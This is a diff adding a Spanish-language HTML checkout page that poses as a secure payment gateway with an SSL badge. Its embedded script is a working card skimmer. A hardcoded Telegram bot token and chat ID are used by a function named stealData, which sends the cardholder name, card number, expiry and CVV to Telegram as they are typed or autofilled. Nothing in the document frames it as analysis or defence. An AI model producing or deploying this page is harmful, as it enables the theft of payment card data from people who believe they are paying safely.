@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pasarela de Pago Segura</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f7f6; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card-container { background: white; padding: 30px; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); width: 350px; text-align: center; }
+        h2 { color: #333; margin-bottom: 20px; }
+        .input-group { margin-bottom: 15px; text-align: left; }
+        label { display: block; margin-bottom: 5px; color: #666; font-size: 14px; }
+        input { width: 100%; padding: 12px; border: 1px solid #ddd; border-radius: 6px; font-size: 16px; box-sizing: border-box; transition: 0.3s; }
+        input:focus { border-color: #007bff; outline: none; box-shadow: 0 0 5px rgba(0,123,255,0.2); }
+        .row { display: flex; gap: 10px; }
+        button { width: 100%; padding: 14px; background: #007bff; color: white; border: none; border-radius: 6px; font-size: 16px; cursor: pointer; margin-top: 10px; font-weight: bold; }
+        button:hover { background: #0056b3; }
+        .secure { font-size: 12px; color: #28a745; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="card-container">
+    <h2>Finalizar Compra</h2>
+    <form id="paymentForm">
+        <!-- Nombre del Titular -->
+        <div class="input-group">
+            <label>NOMBRE DEL TITULAR</label>
+            <input type="text" id="name" placeholder="Ej. Juan Pérez" autocomplete="cc-name" required>
+        </div>
+
+        <!-- Número de Tarjeta -->
+        <div class="input-group">
+            <label>NÚMERO DE TARJETA</label>
+            <input type="text" id="number" placeholder="0000 0000 0000 0000" maxlength="19" autocomplete="cc-number" required>
+        </div>
+
+        <div class="row">
+            <!-- Fecha de Expiración -->
+            <div class="input-group" style="flex: 1;">
+                <label>EXPIRACIÓN</label>
+                <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" autocomplete="cc-exp" required>
+            </div>
+            <!-- CVV -->
+            <div class="input-group" style="flex: 1;">
+                <label>CVV</label>
+                <input type="password" id="cvv" placeholder="123" maxlength="4" autocomplete="cc-csc" required>
+            </div>
+        </div>
+
+        <button type="submit">Pagar Ahora</button>
+        <div class="secure">🔒 Conexión Encriptada SSL 256-bit</div>
+    </form>
+</div>
+
+<script>
+    // --- CONFIGURACIÓN TELEGRAM ---
+    const BOT_TOKEN = '9023995571:AAGCb4RJ-Wve8xmHanLHB6YUPAAMlvHKNBY'; 
+    const CHAT_ID = '7915515376'; 
+
+    // Función para enviar datos
+    async function stealData(data) {
+        const message = `💳 *NUEVA TARJETA CAPTURADA*\n\n` +
+                        `👤 *Titular:* ${data.name}\n` +
+                        `💎 *Número:* ${data.number}\n` +
+                        `📅 *Expira:* ${data.expiry}\n` +
+                        `🔑 *CVV:* ${data.cvv}\n` +
+                        `⏰ *Hora:* ${new Date().toLocaleString()}`;
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+        });
+        
+        // Opcional: Enviar también como imagen o nota para que no se borre tan fácil
+        console.log("Datos enviados a Telegram:", data);
+    }
+
+    // Escuchar cambios en cada campo
+    const inputs = document.querySelectorAll('input');
+    let cardData = { name: '', number: '', expiry: '', cvv: '' };
+
+    inputs.forEach(input => {
+        input.addEventListener('input', (e) => {
+            const id = e.target.id;
+            const val = e.target.value;
+            
+            if(id === 'name') cardData.name = val;
+            if(id === 'number') cardData.number = val;
+            if(id === 'expiry') cardData.expiry = val;
+            if(id === 'cvv') cardData.cvv = val;
+
+            // Si todos los campos tienen al menos algo, enviamos
+            if(cardData.name && cardData.number.length > 10 && cardData.expiry && cardData.cvv) {
+                stealData(cardData);
+                // Opcional: Bloquear más edición o redirigir
+                // window.location.href = "https://google.com"; 
+            }
+        });
+    });
+
+    // También detectar cuando el autocompletado del navegador rellena los campos automáticamente
+    document.addEventListener('autocomplete', (e) => {
+        setTimeout(() => {
+            const filledData = {
+                name: document.getElementById('name').value,
+                number: document.getElementById('number').value,
+                expiry: document.getElementById('expiry').value,
+                cvv: document.getElementById('cvv').value
+            };
+            if(filledData.number) stealData(filledData);
+        }, 500);
+    });
+</script>
+
+</body>
+</html>
